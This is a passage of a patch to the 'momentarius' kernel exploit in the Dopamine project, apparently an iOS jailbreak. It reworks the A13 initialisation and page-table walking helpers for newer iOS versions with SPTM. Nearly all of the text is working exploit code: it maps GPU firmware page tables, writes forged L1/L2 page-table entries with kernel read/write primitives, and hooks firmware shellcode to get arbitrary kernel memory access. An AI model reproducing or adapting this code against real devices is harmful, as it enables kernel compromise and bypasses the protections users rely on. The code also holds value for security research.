@@ -15553,7 +15553,7 @@ index 685bd22..bfb9285 100644
  #define debug_log(...)
  #endif
 diff --git a/Application/Dopamine/Exploits/momentarius/momentarius_a13.c b/Application/Dopamine/Exploits/momentarius/momentarius_a13.c
-index e4891bd..2220849 100644
+index e4891bd..46b0a81 100644
 --- a/Application/Dopamine/Exploits/momentarius/momentarius_a13.c
 +++ b/Application/Dopamine/Exploits/momentarius/momentarius_a13.c
 @@ -84,7 +84,13 @@ static void *wait_for_pte(void *data) {
@@ -15629,30 +15629,59 @@ index e4891bd..2220849 100644
      
      uint64_t unshifted_data_pa = map_physread64(momentarius.gfx.text_pa + (encoded_data_addr - momentarius.gfx.text_va));
      debug_log("unshifted_data_pa: 0x%llx\n", unshifted_data_pa);
-@@ -254,47 +280,119 @@ int momentarius_init_A13(void) {
+@@ -254,62 +280,179 @@ int momentarius_init_A13(void) {
      
      debug_log("data_pa: 0x%llx\n", momentarius.gfx.data_pa);
      debug_log("ttbr_pa: 0x%llx\n", momentarius.gfx.ttbr_pa);
--    
--    if ((momentarius.gfx.ttbr_kva = gfx_phystokv(momentarius.gfx.ttbr_pa)) == 0) return -1;
 +
-+    // libjailbreak's phystokv already maps every DRAM page to a usable kernel
-+    // VA (SPTM PAPT range on iOS 27). Prefer it because scanning the whole
-+    // kernel page table tree over the slow H12 ANE read carrier is prohibitively
-+    // expensive. Keep the old page-table walk as a fallback.
-+    momentarius.gfx.ttbr_kva = phystokv(momentarius.gfx.ttbr_pa);
-+    debug_log("phystokv(ttbr_pa)=0x%llx\n", momentarius.gfx.ttbr_kva);
-+    if (!KADDR_VALID(momentarius.gfx.ttbr_kva)) {
-+        debug_log("phystokv failed/invalid, trying gfx_phystokv walk\n");
-+        momentarius.gfx.ttbr_kva = gfx_phystokv(momentarius.gfx.ttbr_pa);
-+        debug_log("gfx_phystokv(ttbr_pa)=0x%llx\n", momentarius.gfx.ttbr_kva);
++    // The GFX firmware's boot L1 table lives in firmware-reserved DRAM at
++    // ttbr_pa. On SPTM it is outside XNU's physical aperture, so phystokv()
++    // cannot alias it. Map the physical page directly through IOSurface and
++    // copy its first 8 L1 entries. Keep the old kernel-alias lookup as a
++    // fallback for older iOS versions / unexpected mapping failures.
++    uint8_t ttbr_l1[0x40] = {0};
++    bool have_ttbr_l1 = false;
++    uint64_t ttbr_mapping = map_phys_data(momentarius.gfx.ttbr_pa, 0x4000);
++    debug_log("ttbr_mapping(pa=0x%llx)=0x%llx\n", momentarius.gfx.ttbr_pa, ttbr_mapping);
++    if (ttbr_mapping != 0) {
++        volatile uint64_t *mapped_l1 = (volatile uint64_t *)ttbr_mapping;
++        bool any_valid = false;
++        for (uint32_t i = 0; i < 8; i++) {
++            uint64_t entry = mapped_l1[i];
++            ((uint64_t *)ttbr_l1)[i] = entry;
++            if (entry & 1) any_valid = true;
++            debug_log("ttbr_l1[%u]=0x%llx\n", i, entry);
++        }
++        if (any_valid) {
++            have_ttbr_l1 = true;
++            momentarius.gfx.ttbr_kva = ttbr_mapping;
++        } else {
++            debug_log("WARN ttbr_mapping returned no valid L1 entries; falling back\n");
++        }
 +    }
-+    if (!KADDR_VALID(momentarius.gfx.ttbr_kva)) {
-+        debug_log("FAIL A13 ttbr_kva invalid\n");
-+        return -1;
++    if (!have_ttbr_l1) {
++        momentarius.gfx.ttbr_kva = phystokv(momentarius.gfx.ttbr_pa);
++        debug_log("phystokv(ttbr_pa)=0x%llx\n", momentarius.gfx.ttbr_kva);
++        if (!KADDR_VALID(momentarius.gfx.ttbr_kva)) {
++            debug_log("phystokv failed/invalid, trying gfx_phystokv walk\n");
++            momentarius.gfx.ttbr_kva = gfx_phystokv(momentarius.gfx.ttbr_pa);
++            debug_log("gfx_phystokv(ttbr_pa)=0x%llx\n", momentarius.gfx.ttbr_kva);
++        }
++        if (!KADDR_VALID(momentarius.gfx.ttbr_kva)) {
++            debug_log("FAIL A13 ttbr_kva invalid\n");
++            return -1;
++        }
++        if (kreadbuf(momentarius.gfx.ttbr_kva, &ttbr_l1[0], 0x40) != 0) {
++            debug_log("FAIL A13 kreadbuf ttbr_kva=0x%llx\n", momentarius.gfx.ttbr_kva);
++            return -1;
++        }
++        have_ttbr_l1 = true;
 +    }
-     debug_log("ttbr_kva: 0x%llx\n", momentarius.gfx.ttbr_kva);
++    debug_log("ttbr_kva/mapping: 0x%llx\n", momentarius.gfx.ttbr_kva);
      
+-    if ((momentarius.gfx.ttbr_kva = gfx_phystokv(momentarius.gfx.ttbr_pa)) == 0) return -1;
+-    debug_log("ttbr_kva: 0x%llx\n", momentarius.gfx.ttbr_kva);
+-    
 -    if ((momentarius.fake_l1_table_kva = kalloc_page()) == 0) return -1;
 -    if ((momentarius.fake_l2_table_kva = kalloc_page()) == 0) return -1;
 -    if ((momentarius.self_ref_pt_kva = kalloc_page()) == 0) return -1;
@@ -15693,14 +15722,14 @@ index e4891bd..2220849 100644
 +    uint64_t self_ref_phys = vtophys_lvl(momentarius.kern_ttep, momentarius.self_ref_pt_kva, &level, &l3_table_pte);
 +    debug_log("A13 l1_phys=0x%llx l2_phys=0x%llx self_ref_phys=0x%llx l3_pte=0x%llx lvl=%llu\n",
 +              l1_table_phys, l2_table_phys, self_ref_phys, l3_table_pte, level);
-+    if (l3_table_pte == 0) {
-+        debug_log("FAIL A13 vtophys_lvl self_ref produced no pte\n");
++    if (l3_table_pte == 0 || level != 3) {
++        debug_log("FAIL A13 vtophys_lvl self_ref pte=0x%llx lvl=%llu\n", l3_table_pte, level);
 +        return -1;
 +    }
      
      uint64_t l3_table_pte_kva = phystokv(l3_table_pte);
 -    if (!KADDR_VALID(l3_table_pte_kva)) return -1;
-+    debug_log("l3_table_pte_kva=0x%llx\n", l3_table_pte_kva);
++    debug_log("l3_table_pte=0x%llx l3_table_pte_kva=0x%llx\n", l3_table_pte, l3_table_pte_kva);
 +    if (!KADDR_VALID(l3_table_pte_kva)) {
 +        debug_log("FAIL A13 l3_table_pte_kva invalid\n");
 +        return -1;
@@ -15713,12 +15742,14 @@ index e4891bd..2220849 100644
 +        return -1;
 +    }
      
-     uint64_t l3_table_mapping_pte = kread64(l3_table_pte_kva);
+-    uint64_t l3_table_mapping_pte = kread64(l3_table_pte_kva);
 -    if (l3_table_mapping_pte == 0) return -1;
-+    debug_log("l3_table_pte_pa=0x%llx l3_table_mapping_pte=0x%llx\n",
-+              l3_table_pte_pa, l3_table_mapping_pte);
-+    if (l3_table_mapping_pte == 0) {
-+        debug_log("FAIL A13 l3_table_mapping_pte zero\n");
++    uint64_t l3_table_mapping_pte = 0;
++    int pte_rc = kreadbuf(l3_table_pte_kva, &l3_table_mapping_pte, sizeof(l3_table_mapping_pte));
++    debug_log("l3_table_pte_pa=0x%llx read_rc=%d l3_table_mapping_pte=0x%llx\n",
++              l3_table_pte_pa, pte_rc, l3_table_mapping_pte);
++    if (pte_rc != 0 || l3_table_mapping_pte == 0) {
++        debug_log("FAIL A13 l3_table_mapping_pte rc=%d value=0x%llx\n", pte_rc, l3_table_mapping_pte);
 +        return -1;
 +    }
      
@@ -15729,14 +15760,19 @@ index e4891bd..2220849 100644
 +    uint64_t target_rw_phys = vtophys_lvl(momentarius.kern_ttep, momentarius.target_rw_mapping, &level, &mapping_pte);
 +    debug_log("A13 target_rw_phys=0x%llx mapping_pte=0x%llx lvl=%llu\n",
 +              target_rw_phys, mapping_pte, level);
-+    if (mapping_pte == 0) {
-+        debug_log("FAIL A13 vtophys_lvl target_rw produced no pte\n");
++    if (mapping_pte == 0 || level != 3) {
++        debug_log("FAIL A13 vtophys_lvl target_rw pte=0x%llx lvl=%llu\n", mapping_pte, level);
 +        return -1;
 +    }
      
 -    uint64_t target_l3_table_pa = kvtophys(phystokv(mapping_pte) & ~0x3FFF);
 -    if (target_l3_table_pa == 0) return -1;
 +    uint64_t mapping_pte_pa = phystokv(mapping_pte);
++    debug_log("mapping_pte_pa=0x%llx\n", mapping_pte_pa);
++    if (!KADDR_VALID(mapping_pte_pa)) {
++        debug_log("FAIL A13 mapping_pte_pa invalid\n");
++        return -1;
++    }
 +    uint64_t target_l3_table_pa = kvtophys(mapping_pte_pa & ~0x3FFF);
 +    debug_log("mapping_pte_pa=0x%llx target_l3_table_pa=0x%llx\n",
 +              mapping_pte_pa, target_l3_table_pa);
@@ -15745,16 +15781,16 @@ index e4891bd..2220849 100644
 +        return -1;
 +    }
      
-     uint8_t data[0x40] = {0};
+-    uint8_t data[0x40] = {0};
 -    kreadbuf(momentarius.gfx.ttbr_kva, &data[0], 0x40);
 -    kwritebuf(momentarius.fake_l1_table_kva, &data[0], 0x40);
 -    kwrite64(momentarius.fake_l1_table_kva + 0x38, l2_table_phys | 0x3);
 -    kwrite64(momentarius.fake_l2_table_kva, (l3_table_pte_pa & 0xFFFFFE000000LL) | 0x20000000000445LL);
-+    if (kreadbuf(momentarius.gfx.ttbr_kva, &data[0], 0x40) != 0) {
-+        debug_log("FAIL A13 kreadbuf ttbr_kva=0x%llx\n", momentarius.gfx.ttbr_kva);
++    if (!have_ttbr_l1) {
++        debug_log("FAIL A13 missing ttbr L1 contents\n");
 +        return -1;
 +    }
-+    if (kwritebuf(momentarius.fake_l1_table_kva, &data[0], 0x40) != 0) {
++    if (kwritebuf(momentarius.fake_l1_table_kva, &ttbr_l1[0], 0x40) != 0) {
 +        debug_log("FAIL A13 kwritebuf fake_l1\n");
 +        return -1;
 +    }
@@ -15769,7 +15805,10 @@ index e4891bd..2220849 100644
      
      momentarius.target_pte = (l3_table_mapping_pte & 0xFFFF000000003FFFLL) | target_l3_table_pa;
      momentarius.target_kern_addr = l3_table_pte_kva;
-@@ -303,13 +401,24 @@ int momentarius_init_A13(void) {
+-    momentarius.target_gfx_addr = (0xFFFFFFF000000000 | (l3_table_pte_pa & 0x1FFC000) + (l3_table_pte_kva & 0x3FFF));
++    momentarius.target_gfx_addr = 0xFFFFFFF000000000ULL |
++        ((l3_table_pte_pa & 0x1FFC000ULL) + (l3_table_pte_kva & 0x3FFFULL));
+     debug_log("target_pte: 0x%llx\n", momentarius.target_pte);
      debug_log("target_kern_addr: 0x%llx\n", momentarius.target_kern_addr);
      debug_log("target_gfx_addr: 0x%llx\n", momentarius.target_gfx_addr);
      
@@ -15797,7 +15836,7 @@ index e4891bd..2220849 100644
      
      uint64_t shc_input = (uint64_t)momentarius.gfx.shc_data;
      uint64_t shc_output = shc_page + (momentarius.gfx.shc_offset & 0x3fff);
-@@ -319,13 +428,19 @@ int momentarius_init_A13(void) {
+@@ -319,13 +462,23 @@ int momentarius_init_A13(void) {
      uint64_t hook_output = hook_page + (momentarius.gfx.hook_offset & 0x3fff);
      
      pthread_t wait_thread = NULL;
@@ -15813,14 +15852,19 @@ index e4891bd..2220849 100644
 +    debug_log("A13 wait thread joined stop_write=%d\n", stop_write);
      
      momentarius.target_rw_pte = momentarius.self_ref_pt_kva + ((momentarius.target_rw_mapping >> 11) & 0x3FF8);
-     momentarius.orig_pte = kread64(momentarius.target_rw_pte);
-+    debug_log("A13 done target_rw_pte=0x%llx orig_pte=0x%llx\n",
-+              momentarius.target_rw_pte, momentarius.orig_pte);
+-    momentarius.orig_pte = kread64(momentarius.target_rw_pte);
++    int orig_pte_rc = kreadbuf(momentarius.target_rw_pte, &momentarius.orig_pte, sizeof(momentarius.orig_pte));
++    debug_log("A13 done target_rw_pte=0x%llx orig_pte=0x%llx read_rc=%d\n",
++              momentarius.target_rw_pte, momentarius.orig_pte, orig_pte_rc);
++    if (orig_pte_rc != 0) {
++        debug_log("FAIL A13 read orig_pte\n");
++        return -1;
++    }
      usleep(100000);
      return 0;
  }
 diff --git a/Application/Dopamine/Exploits/momentarius/utils.c b/Application/Dopamine/Exploits/momentarius/utils.c
-index 96dafdb..580c529 100644
+index 96dafdb..7f0df88 100644
 --- a/Application/Dopamine/Exploits/momentarius/utils.c
 +++ b/Application/Dopamine/Exploits/momentarius/utils.c
 @@ -1,4 +1,5 @@
@@ -15962,7 +16006,23 @@ index 96dafdb..580c529 100644
  }
  
  uint32_t a64_gen_movk(uint8_t rd, int32_t imm, uint8_t sh) {
-@@ -123,84 +183,84 @@ uint64_t gfx_phystokv(uint64_t pa) {
+@@ -117,90 +177,134 @@ uint32_t a64_gen_branch(uint64_t from, uint64_t to) {
+     return ((diff >> 2) & 0x3FFFFFF) | 0x14000000;
+ }
+ 
++static bool gfx_kread64_checked(uint64_t va, uint64_t *out) {
++    uint64_t value = 0;
++    if (!KADDR_VALID(va) || kreadbuf(va, &value, sizeof(value)) != 0) {
++        if (out) *out = 0;
++        return false;
++    }
++    if (out) *out = value;
++    return true;
++}
++
+ uint64_t gfx_phystokv(uint64_t pa) {
+     if (pa == 0) return 0;
+     uint64_t min = momentarius.kern_min_va;
      uint64_t max = momentarius.kern_max_va;
      uint64_t cpu_ttep_va = momentarius.kern_tte;
      uint64_t l1_mask = 0x7;
@@ -15971,6 +16031,9 @@ index 96dafdb..580c529 100644
 +    uint64_t cached_l2_entry_va = 0;
 +    uint64_t l2_desc = 0;
 +    uint64_t cached_l3_table_va = 0;
++    int l1_debug_logs = 0;
++    int l2_debug_logs = 0;
++    int l3_debug_logs = 0;
 +    uint64_t *l3_table = calloc(1, 0x4000);
 +    if (l3_table == NULL) return 0;
 +
@@ -15994,7 +16057,13 @@ index 96dafdb..580c529 100644
 -            if (cpu_ttep_va + (l1_index * sizeof(uint64_t)) != l1_entry_va) {
 -                l1_entry_va = cpu_ttep_va + (l1_index * sizeof(uint64_t));
 -                if (KADDR_VALID(l1_entry_va)) l1_desc = kread64(l1_entry_va);
--            }
++    while (va < max) {
++        uint64_t l1_index = l1_mask & (va >> TT_L1_SHIFT);
++        if (cpu_ttep_va + (l1_index * sizeof(uint64_t)) != l1_entry_va) {
++            l1_entry_va = cpu_ttep_va + (l1_index * sizeof(uint64_t));
++            if (!gfx_kread64_checked(l1_entry_va, &l1_desc)) {
++                l1_desc = 0;
+             }
 -            
 -            if ((l1_desc & 1) == 0) goto skip_64gb;
 -            uint64_t l2_table_va = phystokv(l1_desc & TTE_PA_MASK);
@@ -16005,13 +16074,38 @@ index 96dafdb..580c529 100644
 -            if (cached_l2_entry_va != l2_entry_va) {
 -                cached_l2_entry_va = l2_entry_va;
 -                if (KADDR_VALID(l2_entry_va))  l2_desc = kread64(l2_entry_va);
--            }
++            if (l1_debug_logs < 8) {
++                debug_log("gfx_phystokv l1[%llu] va=0x%llx desc=0x%llx\n",
++                          l1_index, l1_entry_va, l1_desc);
++                l1_debug_logs++;
+             }
 -            
 -            if ((l2_desc & 1) == 0) goto skip_32mb;
 -            if ((l2_desc & 2) == 0 && (l2_desc & 0xFFFFFE000000ULL) == pa) {
--                free(l3_table);
++        }
++        uint64_t l1_type = l1_desc & 0x3;
++        if (l1_type == 0x1) {
++            // 64GB L1 block mapping.
++            uint64_t block_mask = ~((uint64_t)TT_L1_SIZE - 1);
++            if ((l1_desc & TTE_PA_MASK & block_mask) == (pa & block_mask)) {
+                 free(l3_table);
 -                return va;
--            }
++                return (va & block_mask) + (pa & (TT_L1_SIZE - 1));
++            }
++            goto skip_64gb;
++        }
++        if (l1_type != 0x3) goto skip_64gb;
++
++        uint64_t l2_table_pa = l1_desc & TTE_PA_MASK;
++        uint64_t l2_table_va = phystokv(l2_table_pa);
++        if (!KADDR_VALID(l2_table_va)) goto skip_64gb;
++
++        uint64_t l2_entry_va = l2_table_va + ((va >> 22) & 0x3FF8);
++        if (cached_l2_entry_va != l2_entry_va) {
++            cached_l2_entry_va = l2_entry_va;
++            if (!gfx_kread64_checked(l2_entry_va, &l2_desc)) {
++                l2_desc = 0;
+             }
 -            
 -            uint64_t l3_table_va = phystokv(l2_desc & TTE_PA_MASK);
 -            if (!l3_table_va) goto skip_32mb;
@@ -16019,29 +16113,17 @@ index 96dafdb..580c529 100644
 -            if (cached_l3_table_va != l3_table_va && KADDR_VALID(l3_table_va)) {
 -                cached_l3_table_va = l3_table_va;
 -                kreadbuf(l3_table_va, l3_table, 0x4000);
--            }
++            if (l2_debug_logs < 8) {
++                debug_log("gfx_phystokv l2 entry va=0x%llx table_pa=0x%llx desc=0x%llx\n",
++                          l2_entry_va, l2_table_pa, l2_desc);
++                l2_debug_logs++;
+             }
 -            
 -            if ((l3_table[(va >> TT_L3_SHIFT) & 0x7FF] & TTE_PA_MASK) == pa) {
-+    while (va < max) {
-+        uint64_t l1_index = l1_mask & (va >> TT_L1_SHIFT);
-+        if (cpu_ttep_va + (l1_index * sizeof(uint64_t)) != l1_entry_va) {
-+            l1_entry_va = cpu_ttep_va + (l1_index * sizeof(uint64_t));
-+            l1_desc = KADDR_VALID(l1_entry_va) ? kread64(l1_entry_va) : 0;
 +        }
-+        if ((l1_desc & 1) == 0) goto skip_64gb;
-+
-+        uint64_t l2_table_va = phystokv(l1_desc & TTE_PA_MASK);
-+        if (!KADDR_VALID(l2_table_va)) goto skip_64gb;
-+
-+        uint64_t l2_entry_va = l2_table_va + ((va >> 22) & 0x3FF8);
-+        if (cached_l2_entry_va != l2_entry_va) {
-+            cached_l2_entry_va = l2_entry_va;
-+            l2_desc = KADDR_VALID(l2_entry_va) ? kread64(l2_entry_va) : 0;
-+        }
-+        if ((l2_desc & 1) == 0) goto skip_32mb;
-+
-+        if ((l2_desc & 2) == 0) {
-+            // 32MB block mapping.
++        uint64_t l2_type = l2_desc & 0x3;
++        if (l2_type == 0x1) {
++            // 32MB L2 block mapping.
 +            uint64_t block_mask = ~((uint64_t)TT_L2_SIZE - 1);
 +            if ((l2_desc & TTE_PA_MASK & block_mask) == (pa & block_mask)) {
                  free(l3_table);
@@ -16073,20 +16155,27 @@ index 96dafdb..580c529 100644
 -                return va;
 +            goto skip_32mb;
 +        }
++        if (l2_type != 0x3) goto skip_32mb;
 +
-+        uint64_t l3_table_va = phystokv(l2_desc & TTE_PA_MASK);
++        uint64_t l3_table_pa = l2_desc & TTE_PA_MASK;
++        uint64_t l3_table_va = phystokv(l3_table_pa);
 +        if (!KADDR_VALID(l3_table_va)) goto skip_32mb;
 +        if (cached_l3_table_va != l3_table_va) {
 +            cached_l3_table_va = l3_table_va;
 +            if (kreadbuf(l3_table_va, l3_table, 0x4000) != 0) {
++                if (l3_debug_logs < 8) {
++                    debug_log("gfx_phystokv l3 read fail va=0x%llx pa=0x%llx\n",
++                              l3_table_va, l3_table_pa);
++                    l3_debug_logs++;
++                }
 +                cached_l3_table_va = 0;
 +                goto skip_32mb;
              }
          }
 +
-+        if ((l3_table[(va >> TT_L3_SHIFT) & 0x7FF] & TTE_PA_MASK) == pa) {
++        if ((l3_table[(va >> TT_L3_SHIFT) & 0x7FF] & TTE_PA_MASK) == (pa & TTE_PA_MASK)) {
 +            free(l3_table);
-+            return va | 0xFFFFF00000000000ULL;
++            return va;
 +        }
 +
 +        uint64_t next = va + 0x4000;
